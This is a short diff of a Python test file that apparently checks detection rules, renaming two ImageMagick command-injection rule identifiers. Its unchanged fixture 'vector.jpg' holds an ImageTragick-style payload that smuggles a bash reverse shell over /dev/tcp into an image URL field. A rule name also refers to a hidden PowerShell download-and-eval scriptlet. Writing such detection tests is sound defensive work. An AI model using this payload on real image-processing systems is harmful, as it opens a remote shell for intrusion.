@@ -6,8 +6,8 @@ import subprocess
 import tempfile
 
 repo = Path(__file__).resolve().parents[2]
-vector = 'objectives/execution/exploit/command-injection::imagemagick-vector-url-shell-injection'
-reverse = 'objectives/execution/exploit/command-injection::imagemagick-vector-interactive-tcp-shell'
+vector = 'objectives/execution/exploit/command-injection/exploit-delivery::imagemagick-vector-url-shell-injection'
+reverse = 'objectives/execution/exploit/command-injection/exploit-delivery::imagemagick-vector-interactive-tcp-shell'
 scriptlet = 'objectives/execution/interpreter/script/wsh::scriptlet-hidden-powershell-download-eval'
 cases = {
     'vector.jpg': ("push graphic-context\nfill 'url(https://example.invalid/\"|bash -i >& /dev/tcp/127.0.0.1/1234 0>&1\")'\npop graphic-context\n", {vector, reverse}),
